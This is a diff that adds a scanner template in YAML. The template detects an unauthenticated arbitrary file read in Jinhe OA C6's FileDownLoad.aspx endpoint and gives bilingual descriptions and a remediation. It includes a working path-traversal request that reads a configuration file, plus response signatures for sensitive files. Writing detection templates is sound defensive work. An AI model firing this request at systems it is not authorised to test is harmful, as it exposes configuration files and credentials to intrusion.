@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0424
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /c6/JHSoft.Web.CustomQuery/FileDownLoad.aspx?FilePath=../Resource/JHFileConfig.ini
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0
+      for 16-bit app support
+      <configuration
+      <web-app
+      [core]
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - aspx
+  - java
+Tech:
+  - jinhe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 金和OAC6-FileDownLoad.aspx任意文件读取漏洞
+    Description: |-
+      金和网络是专业信息化服务商,为城市监管部门提供了互联网+监管解决方案,为企事业单位提供组织协同OA系统开发平台,电子政务一体化平台,智慧电商平台等服务。
+      金和OA C6 FileDownLoad.aspx接口存在任意文件读取漏洞，未经身份验证攻击者可通过该漏洞读取系统重要文件（如数据库配置文件、系统配置文件）、数据库配置文件等等，导致网站处于极度不安全状态。
+      响应体出现 `root:x:0:0`、`for 16-bit app support`、`<configuration`、`<web-app`、`[core]`（常见敏感文件内容特征（未能从请求里识别具体文件名））——文件内容被读出来了，是硬证据。
+      只读不写、无副作用；目标对路径做了规范化/WAF 拦截时不命中；若请求的文件名与特征不匹配（例如实际读的是别的文件），请按目标文件补 Content。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；不要用用户输入直接拼接文件路径；Web 进程以最小权限运行、限制可读目录。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: Jinhe OA C6 FileDownLoad.aspx Arbitrary File Read Vulnerability
+    Description: |-
+      Jinhe Network is a professional informatization service provider, providing Internet+ supervision solutions for city regulators, and providing enterprises and public institutions with services such as organizational collaboration OA system development platforms, integrated e-government platforms, and smart e-commerce platforms.
+      An arbitrary file read vulnerability exists in the Jinhe OA C6 FileDownLoad.aspx endpoint; an unauthenticated attacker can exploit this vulnerability to read important system files (such as database configuration files and system configuration files), database configuration files, and more, leaving the website in an extremely insecure state.
+      The response body contains `root:x:0:0`, `for 16-bit app support`, `<configuration`, `<web-app`, `[core]` (common sensitive-file content signatures (the specific file name could not be identified from the request)) — file contents were read out, which is hard evidence.
+      Read-only with no side effects; no match if the target normalizes the path or a WAF blocks it; if the requested file name does not match the signatures (e.g., a different file is actually read), supplement Content according to the target file.
+    Solution: Validate file path parameters against a whitelist and normalize them (reject `..`); do not build file paths by directly concatenating user input; run the web process with least privilege and restrict readable directories.
+    AffectedProducts: The corpus does not specify exact versions (see the original References links)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: https://github.com/dontian122/POC
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
